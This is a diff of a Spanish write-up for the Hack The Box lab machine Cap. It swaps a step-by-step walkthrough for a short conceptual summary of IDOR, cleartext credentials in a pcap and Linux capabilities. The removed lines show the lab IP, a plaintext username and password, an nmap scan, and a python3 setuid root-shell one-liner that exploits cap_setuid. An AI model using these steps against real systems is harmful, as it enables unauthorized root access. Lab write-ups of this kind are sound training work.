@@ -1,98 +1,25 @@
+# Cap · Hack The Box
 
-# Hack The Box - Cap Writeup 🛡️
+**Linux · Fácil** | [Índice de máquinas](../../../README.md)
 
-![HTB Cap](https://img.shields.io/badge/HTB-Cap-green.svg) ![Difficulty-Easy](https://img.shields.io/badge/Difficulty-Easy-green.svg) ![Category-Linux](https://img.shields.io/badge/Category-Linux-blue.svg)
+Cap es un laboratorio sobre control de acceso en aplicaciones web, análisis de tráfico y permisos en Linux.
 
-Este es el reporte detallado de la resolución de la máquina **Cap** de Hack The Box. Se cubren todas las fases: desde el reconocimiento inicial hasta la escalada de privilegios.
+## Reconocimiento
 
----
+El escaneo con Nmap identificó tres servicios disponibles: FTP, SSH y HTTP.
 
-## 📊 Información de la Máquina
+![Resultado de Nmap con los servicios FTP, SSH y HTTP](./assets/nmap.png)
 
-- **Nombre:** Cap
-- **IP Target:** `10.10.10.245`
-- **Sistema Operativo:** Linux
-- **Dificultad:** Fácil
+## Control de acceso web
 
----
+El panel permitía acceder a capturas de red sin comprobar si pertenecían al usuario. Este fallo de autorización se conoce como IDOR. El servidor debe comprobar el permiso sobre cada captura, tanto al consultarla como al descargarla.
 
-## 🛠️ Paso 1: Reconocimiento e Enumeración
+## Análisis de tráfico
 
-### Escaneo de RED (Nmap)
+En Wireshark se revisó el tráfico de la captura. El laboratorio ilustra el riesgo de transmitir credenciales mediante protocolos sin cifrado y de reutilizarlas entre servicios.
 
-Se inicia con un escaneo exhaustivo de servicios y versiones:
+![Captura de Wireshark con la lista de paquetes TCP y HTTP](./assets/0.pcap.png)
 
-```bash
-nmap -sV -sC -Pn 10.10.10.245
-```
+## Permisos en Linux
 
-**Resultado del escaneo:**
-
-- **Puerto 21/TCP (FTP):** vsftpd 3.0.3 - Permite transferencia de archivos
-- **Puerto 22/TCP (SSH):** OpenSSH 8.2p1 - Acceso remoto
-- **Puerto 80/TCP (HTTP):** Gunicorn - Servidor web con Security Dashboard
-
----
-
-## 🛠️ Paso 2: Análisis de Vulnerabilidades Web (IDOR)
-
-Al explorar el sitio web en el puerto 80, encontramos la funcionalidad **Security Snapshot**. Esta herramienta genera capturas de tráfico.
-
-- La URL inicial es `http://10.10.10.245/data/1`
-- Probamos vulnerabilidad **IDOR** cambiando el ID a `0`
-- En `http://10.10.10.245/data/0`, descargamos el archivo `0.pcap`
-
----
-
-## 🛠️ Paso 3: Explotación (Análisis PCAP)
-
-Analizamos el archivo de tráfico usando Wireshark. Al filtrar por FTP, encontramos credenciales en texto plano:
-
-```
-Usuario: nathan
-Contraseña: Buck37p4nd4
-```
-
----
-
-## 🛠️ Paso 4: Foothold (Acceso Inicial)
-
-Accedemos vía SSH:
-
-```bash
-ssh nathan@10.10.10.245
-```
-
-Obtenemos la flag de usuario:
-
-```bash
-cat /home/nathan/user.txt
-```
-
----
-
-## 🛠️ Paso 5: Escalada de Privilegios (Root)
-
-Buscamos archivos con capacidades especiales:
-
-```bash
-getcap -r / 2>/dev/null
-```
-
-**Resultado crítico:**
-```
-/usr/bin/python3.8 = cap_setuid+ep
-```
-
-Explotamos la capacidad `cap_setuid`:
-
-```bash
-python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
-```
-
-Verificamos y obtenemos la flag de root:
-
-```bash
-whoami
-cat /root/root.txt
-```
+Una capacidad excesiva concedida a un intérprete ampliaba los privilegios disponibles para un usuario local. La revisión de capacidades de los ejecutables ayuda a detectar estos permisos y a retirar los que el servicio no necesita.
